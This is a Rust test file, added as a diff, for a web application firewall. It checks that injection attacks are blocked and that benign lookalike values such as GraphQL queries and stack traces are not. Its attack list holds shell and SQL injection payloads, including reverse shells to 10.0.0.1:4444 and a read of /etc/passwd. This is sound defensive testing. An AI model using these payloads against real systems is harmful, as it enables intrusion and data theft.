@@ -1,0 +1,74 @@
+//! Legitimate values that look like shell or SQL injection (GraphQL, delimited lists and
+//! beacons, bot-manager sensor strings, stack traces, cookies), each beside the attacks
+//! the narrowed rules must still block. The benign values are made up in the shape of
+//! recorded traffic (open-appsec benchmark, development half); none is copied from it.
+
+use pattern_guard_waf::Inspector;
+
+const BLOCK: f64 = 7.0;
+
+fn score(w: &Inspector, location: &str, v: &str) -> f64 {
+    w.inspect_value(location, v, false).map_or(0.0, |f| f.score)
+}
+
+/// Command and SQL injection that every narrowing must keep blocking.
+#[test]
+fn shell_and_sql_attacks_still_block() {
+    let w = Inspector::new();
+    for attack in [
+        ";id",
+        "|id",
+        // (`id` in backticks alone is Markdown's inline code: 4 before and after)
+        "127.0.0.1`id`",
+        ";`id`",
+        "$(id)",
+        "; ls -la",
+        "&& cat /etc/passwd",
+        "| nc -e /bin/sh 10.0.0.1 4444",
+        "x;ls|nc 10.0.0.1 4444",
+        "a|id|",
+        "\"|id|\"",
+        "127.0.0.1\nuname -a",
+        "127.0.0.1\n/usr/bin/id",
+        "127.0.0.1 | id",
+        "x;id;whoami;uname",
+        "d=/dev&&(sh)0>$d/tcp/10.0.0.1/4444",
+        "' or 1=1--",
+        "1 or 1=1",
+        "'||'1'='1",
+        "1;select pg_sleep(5)",
+    ] {
+        let s = score(&w, "query:q", attack);
+        assert!(s >= BLOCK, "{attack:?} scored {s}");
+    }
+}
+
+/// GraphQL queries, delimited lists, beacons and stack traces.
+#[test]
+fn shell_lookalikes_stay_below_block() {
+    let w = Inspector::new();
+    for (location, v) in [
+        (
+            "json.query",
+            "query Order($id: ID!) {\n  order(id: $id) {\n    id\n    date\n    node {\n      id\n      time\n      zip\n    }\n  }\n}",
+        ),
+        ("json.query", "{\n  viewer {\n    id\n    login\n  }\n}"),
+        ("body:c9", "color|cat|size"),
+        ("cookie:pv", "shop.example|cc|tabs|cart"),
+        (
+            "body",
+            "$a=1|1|_load_|-|1700000000000|fetch|9|rm|x|svn|2|fetch|_load_|cat|7",
+        ),
+        (
+            "json.stack",
+            "TypeError: a is undefined\n    at render (<anonymous>:12:34)\n    at <inline>:485:17374\n    at w (app.js:1:200)",
+        ),
+        (
+            "json.sensor_data",
+            "k3;w&q9|ab x7;df@z|nl{;pr 5&ul|q,a]r:n/as -x|w.5 3|sh9 ;",
+        ),
+    ] {
+        let s = score(&w, location, v);
+        assert!(s < BLOCK, "{location} {v:?} scored {s}");
+    }
+}
